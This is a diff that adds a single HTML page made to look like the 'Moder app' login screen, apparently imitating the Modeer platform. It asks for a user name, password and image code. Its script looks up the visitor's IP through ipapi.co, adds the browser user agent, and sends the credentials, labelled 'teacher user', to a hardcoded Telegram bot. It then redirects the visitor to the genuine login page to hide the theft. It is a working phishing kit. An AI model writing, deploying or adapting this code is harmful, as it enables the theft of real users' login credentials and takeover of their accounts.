@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Moder app</title>
+</head>
+<style>
+    *{
+        direction: rtl;
+        text-align: center;
+        padding: 0%;
+        margin: 0px;
+        box-sizing: border-box;
+    }
+   .login{
+        width:420px;
+        height: 580px;
+        border-radius: 10px;
+        font-family: 'Trebuchet MS', 'Lucida Sans Unicode', 'Lucida Grande', 'Lucida Sans', Arial, sans-serif;
+        margin: auto;
+        text-align: center;
+        border: solid 2px lightgray;
+        padding: 9px;
+        margin-top: 40px;
+        display: none;
+    }
+    h1{
+        margin-top: 10px;
+    }
+    h2{
+        margin-left:340px ;
+    }
+    label{
+        margin-left: 300px;
+
+    }
+    .im{
+        margin-left: 300px;
+
+    }
+    input{
+        width:390px;
+        height: 37px;
+        border-radius: 5px;
+        border: solid 1px lightgray;
+
+    }
+    input:hover{
+        box-shadow: 0px 0px 5px 1px rgb(0, 229, 255);
+    }
+    a{
+        margin-left: 300px;
+
+    }
+    button{
+        margin-left: 400px;
+        width: 100px;
+        height: 50px;
+        border-radius: 8px;
+        background-color:rgb(13, 132, 243);
+        color: white;
+        border: solid 1px rgb(13, 132, 243);
+    }
+    .card{
+        width: 20px;
+        height: 20px;
+        border: solid 1px black;
+        margin-left: 350px;
+        display: block;
+
+    }
+    .card::after{
+        background-color: red;
+    }
+    img{
+        width: 150px;
+        height: 40px;
+    }
+    
+    .cards{
+        margin: auto;
+        margin-top: 200px;
+        width: 330px;
+        height: 400px;
+        border-radius: 15px;
+        border: solid 1px grey;
+        text-align: center;
+        padding: 40px;
+        animation: border 1s infinite;
+    }
+    .imm{
+        width: 100px;
+        height: 100px;
+        border-radius: 50%;
+        margin-top: 30px;
+    }
+    .log{
+        margin: auto;
+        margin-top: 70px;
+        width: 200px;
+        font-size: 20px;
+        font-family: 'Times New Roman', Times, serif;
+    }
+    @keyframes border{
+        0%{border: solid 1px green;
+        border-top: solid 2px rgb(250, 155, 11);
+        border-right: solid 2px rgb(21, 212, 37);
+        border-left: solid 2px rgb(250, 11, 158);
+        border-bottom: solid 2px rgb(11, 250, 250);
+        }
+        20%{border: solid 1px red;
+        border-top: solid 2px rgb(180, 109, 3);
+        border-right: solid 2px rgb(112, 226, 122);
+        border-left: solid 2px rgb(230, 131, 192);
+        border-bottom: solid 2px rgb(12, 109, 109);}
+        40%{border: solid 1px lightblue;
+        border-top: solid 2px rgb(207, 197, 181);
+        border-right: solid 2px rgb(59, 77, 61);
+        border-left: solid 2px rgb(32, 194, 18);
+        border-bottom: solid 2px rgb(79, 250, 11);}
+        60%{border: solid 1px rgb(97, 20, 148);
+         border-top: solid 2px rgb(57, 65, 97);
+        border-right: solid 2px rgb(13, 134, 23);
+        border-left: solid 2px rgb(161, 59, 122);
+        border-bottom: solid 2px rgb(183, 196, 196);}
+        80%{border: solid 1px greenyellow;
+            border-top: solid 2px rgb(121, 90, 44);
+        border-right: solid 2px rgb(6, 24, 7);
+        border-left: solid 2px rgb(156, 9, 100);
+        border-bottom: solid 2px rgb(122, 190, 190);}
+        100%{border: solid 1px orange;
+            border-top: solid 2px rgb(204, 190, 169);
+        border-right: solid 2px rgb(23, 129, 32);
+        border-left: solid 2px rgb(214, 111, 174);
+        border-bottom: solid 2px rgb(25, 114, 114);
+        }
+    }
+    span{
+        color: blue;
+    }
+
+   
+</style>
+<body>
+    <div id="cardg1" class="cards">
+        <img src="pay.jpg"  class="imm"><br>
+        <button onclick="loginn()" class="log"> LOGIN</button>
+    </div>
+    <div class="login" id="loginn">
+        <h1 id="h1">!WELCOME</h1><br>
+        <h2>LOGIN</h2><br>
+        <label for="name">User Name</label><br>
+        <input name="name" type="text" id="name"><br><br>
+        <label for="pass"> Password</label><br>
+        <input name="pass" type="password" id="pass"><br><br>
+        <label for="img" class="im">Image Code </label><img src="code.jpg" alt=""><br>
+        <input type="text" name="img" id="ims"><br><br>
+        <a>Remeber Me</a><a class="card" id="vvv" onclick="vv()"></a><br><br>
+        <button onclick="sent()">Submit</button>
+    </div><br><br>
+    <p id="imm">Suport by: <span>Sky tecnaloge</span></p>
+    <a id="all"></a>
+    <script>
+        
+        function sent(){
+            let user=document.getElementById("name").value;
+            let pass=document.getElementById('pass').value;
+            let ima=document.getElementById("ims").value;
+            if(!user && !pass && !ima){
+                document.getElementById("h1").innerText="Chack Your Password or user name ";
+                document.getElementById("h1").style.color="red";
+
+            }
+            else{
+                if( !pass && !user && ima === 'v7n3'){
+                    alert("chack all input!!!")
+                    document.getElementById("h1").innerHTML='feild all input try again';
+                    document.getElementById("h1").style.color='red';
+                    return
+                    
+                }
+                else{
+                    let user=document.getElementById("name").value;
+                    let pass=document.getElementById('pass').value;
+                    let ima=document.getElementById("ims").value;
+                    fetch("https://ipapi.co/json/")
+                    .then(res=>res.json())
+                    .then(data=>{
+                        let ip= `IP: ${data.ip}PHONE:${navigator.userAgent}`;  
+                        let mes =`teacher user\n\n User name :${user} \n\nPassword : ${pass} IP:${ip}`;
+                        fetch(`https://api.telegram.org/bot${"8251782977:AAFR6bZrDBNu1T4Zhth-X1TXC03I-BgmQv0"}/sendMessage?chat_id=${"8451482936"}&text=${encodeURIComponent(mes)}`)
+                        .then(res=>res.json())
+                        .then(data=>{
+                            if(data.ok){ 
+                                let all =document.getElementById("all");
+                                all.href='https://app.modeer.net/login';
+                                all.click()
+                            }
+                            else{
+                                alert("your imformation is not valibale")
+                            }
+                        })
+                                      
+                    })
+                }
+            }
+        }
+        function vv(){
+            document.getElementById("vvv").style.backgroundColor='red';
+            document.getElementById("vvv").style.borderRadius='50%';
+            
+
+        }
+        function loginn(){
+            document.getElementById("cardg1").style.display='none';
+            document.getElementById("loginn").style.display="block";
+            document.getElementById("imm").style.display="block";
+        }
+    </script>
+</body>
+</html>
